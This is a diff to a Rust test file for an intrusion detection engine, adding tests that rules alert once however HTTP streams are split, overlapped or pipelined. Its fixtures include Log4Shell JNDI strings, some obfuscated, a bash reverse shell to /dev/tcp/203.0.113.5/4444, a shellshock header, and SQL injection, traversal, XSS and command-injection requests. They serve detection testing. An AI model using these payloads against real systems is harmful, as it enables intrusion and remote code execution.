@@ -4,6 +4,7 @@
 use ids_core::config::DetectConfig;
 use ids_core::Alert;
 use ids_detect::{load_rules, Engine, RuleSet};
+use ids_net::http;
 use ids_net::{AppLayer, Packet, TcpFlags, Transport};
 
 const ISN: u32 = u32::MAX - 20; // wraps around within every stream
@@ -11,6 +12,16 @@ const ISN: u32 = u32::MAX - 20; // wraps around within every stream
 fn shipped() -> RuleSet {
     let rules = concat!(env!("CARGO_MANIFEST_DIR"), "/../../rules").into();
     load_rules(&[rules], &DetectConfig::default().vars).unwrap()
+}
+
+/// The shipped network rules without their rate limits, which would hide a
+/// second alert for the same thing.
+fn unlimited() -> RuleSet {
+    let yaml = include_str!("../../../rules/network.yaml");
+    let kept: Vec<&str> = yaml.lines().filter(|l| !l.trim_start().starts_with("threshold:")).collect();
+    let mut set = RuleSet::default();
+    set.add_yaml(&kept.join("\n"), "test", &DetectConfig::default().vars).unwrap();
+    set
 }
 
 fn rule(network: &str) -> RuleSet {
@@ -34,7 +45,7 @@ fn packet(port: u16, seq: u32, flags: u8, data: &[u8], n: usize) -> Packet {
         wire_len: 54 + data.len(),
         payload: data.to_vec(),
         payload_missing: 0,
-        app: AppLayer::None,
+        app: http::parse(data).map_or(AppLayer::None, AppLayer::Http),
     }
 }
 
@@ -76,8 +87,11 @@ fn count(alerts: &[Alert], id: &str) -> usize {
 #[test]
 fn attacks_split_any_way_alert_once() {
     let rules = shipped();
-    let attacks: [(&str, u16, &str); 9] = [
+    let attacks: [(&str, u16, &str); 12] = [
         ("NET-1014", 9200, "user=${jndi:ldap://203.0.113.5/a}"),
+        ("NET-1014", 9200, "user=${${lower:j}${lower:n}di:ldap://203.0.113.5/a}"),
+        ("NET-1014", 9200, "user=${j${::-n}di:rmi://203.0.113.5/a}"),
+        ("NET-1014", 9200, "user=%24%7B%24%7Blower:j%7Dndi%3Aldap%3A//203.0.113.5/a%7D"),
         ("NET-1014", 9200, "user=${${lower:j}${lower:n}${lower:d}${lower:i}:ldap://203.0.113.5/a}"),
         ("NET-1014", 9200, "user=${j${::-}ndi:rmi://203.0.113.5/a}"),
         ("NET-1050", 4444, "bash -i >& /dev/tcp/203.0.113.5/4444 0>&1"),
@@ -104,6 +118,102 @@ fn attacks_split_any_way_alert_once() {
             assert_eq!(count(&alerts, id), expected, "{id} {attack:?}, {how}");
         }
     }
+}
+
+/// `attack` must alert once, however the stream is delivered.
+fn check_requests(id: &str, stream: &[u8]) {
+    let rules = unlimited();
+    for (how, parts) in deliveries(stream.len()) {
+        let alone = |p: &&(usize, usize)| count(&send(&rules, 80, stream, &[**p]), id) > 0;
+        let expected = match how.ends_with("overlapping") || how.ends_with("twice") {
+            true => parts.iter().filter(alone).count().max(1),
+            false => 1,
+        };
+        let n = count(&send(&rules, 80, stream, &parts), id);
+        assert_eq!(n, expected, "{id} {:?}, {how}", String::from_utf8_lossy(stream));
+    }
+}
+
+#[test]
+fn split_requests_alert_once_for_the_request_line_and_headers() {
+    let get = |uri: &str, headers: &str| format!("GET {uri} HTTP/1.1\r\nHost: a\r\n{headers}\r\n");
+    for (id, request) in [
+        ("NET-1004", get("/", "User-Agent: sqlmap/1.7\r\n")),
+        ("NET-1010", get("/?q=1+UNION+SELECT+x", "")),
+        ("NET-1011", get("/../../b", "")),
+        ("NET-1012", get("/?q=;wget+x", "")),
+        ("NET-1013", get("/?q=<script>x", "")),
+        ("NET-1015", get("/", "X: () { :;}; id\r\n")),
+        ("NET-1016", get("/.git/config", "")),
+        ("NET-1017", get("/a.php?cmd=x", "")),
+        ("NET-1021", get("/", "Authorization: Basic eA==\r\n")),
+        ("NET-1053", get("/a.exe", "")),
+    ] {
+        check_requests(id, request.as_bytes());
+        check_requests(id, request.replace("\r\n", "\n").as_bytes());
+    }
+    let chunked = b"POST /.git/config HTTP/1.1\r\nTransfer-Encoding: chunked\r\n\r\n2\r\nab\r\n0\r\n\r\n";
+    check_requests("NET-1016", chunked);
+}
+
+#[test]
+fn split_requests_alert_once_for_the_body() {
+    for request in [
+        "POST /p HTTP/1.1\r\nContent-Length: 14\r\n\r\nip=1;cat+/etc/x",
+        "POST /p HTTP/1.1\r\nTransfer-Encoding: chunked\r\n\r\n6\r\nip=1;c\r\n4\r\nat+x\r\n0\r\n\r\n",
+        // Fewer bytes than announced, so that it never completes.
+        "POST /p HTTP/1.1\r\nContent-Length: 9000\r\n\r\nip=1;cat /x",
+    ] {
+        let mut parts = Vec::new();
+        for cut in 1..request.len() {
+            parts.push(vec![(0, cut), (cut, request.len())]);
+        }
+        parts.push(vec![(0, request.len())]);
+        parts.push((0..request.len()).map(|i| (i, i + 1)).collect());
+        for parts in parts {
+            let mut engine = Engine::new(&DetectConfig::default(), unlimited()).unwrap();
+            let mut out = Vec::new();
+            for (n, &(a, b)) in parts.iter().enumerate() {
+                let p = packet(80, 1 + a as u32, TcpFlags::ACK, &request.as_bytes()[a..b], n);
+                engine.process_packet(&p, &mut out);
+            }
+            let end = packet(80, 1 + request.len() as u32, TcpFlags::ACK | TcpFlags::FIN, b"", parts.len());
+            engine.process_packet(&end, &mut out);
+            assert_eq!(count(&out, "NET-1012"), 1, "{request:?} in {} parts, first {:?}", parts.len(), parts[0]);
+        }
+    }
+}
+
+#[test]
+fn every_pipelined_request_is_inspected() {
+    let stream = b"GET /ok HTTP/1.1\r\n\r\nGET /.git/config HTTP/1.1\r\n\r\nGET /../.. HTTP/1.1\r\n\r\nGET /.git/HEAD HTTP/1.1\r\n\r\n";
+    for (how, parts) in deliveries(stream.len()) {
+        if how.ends_with("overlapping") || how.ends_with("twice") {
+            continue;
+        }
+        let out = send(&unlimited(), 80, stream, &parts);
+        assert_eq!((count(&out, "NET-1016"), count(&out, "NET-1011")), (2, 1), "{how}");
+    }
+}
+
+#[test]
+fn split_requests_reach_threat_intel() {
+    let dir = std::env::temp_dir().join(format!("ids-reassembly-{}", std::process::id()));
+    std::fs::create_dir_all(&dir).unwrap();
+    std::fs::write(dir.join("bad.txt"), "evil.example\n").unwrap();
+    let toml = format!("[[intel.lists]]\nname = 'bad'\npath = '{}'", dir.join("bad.txt").display());
+    let cfg: DetectConfig = toml::from_str(&toml).unwrap();
+    let stream = b"GET /a HTTP/1.1\r\nHost: www.evil.example\r\n\r\n";
+    for cut in 1..stream.len() {
+        let mut engine = Engine::new(&cfg, RuleSet::default()).unwrap();
+        let mut out = Vec::new();
+        for (n, (a, b)) in [(0, cut), (cut, stream.len())].into_iter().enumerate() {
+            engine.process_packet(&packet(80, a as u32, TcpFlags::ACK, &stream[a..b], n), &mut out);
+        }
+        assert_eq!(count(&out, "INTEL-DOMAIN"), 1, "cut at {cut}");
+        assert_eq!(engine.snapshot().http_requests, 1, "cut at {cut}");
+    }
+    std::fs::remove_dir_all(&dir).unwrap();
 }
 
 #[test]
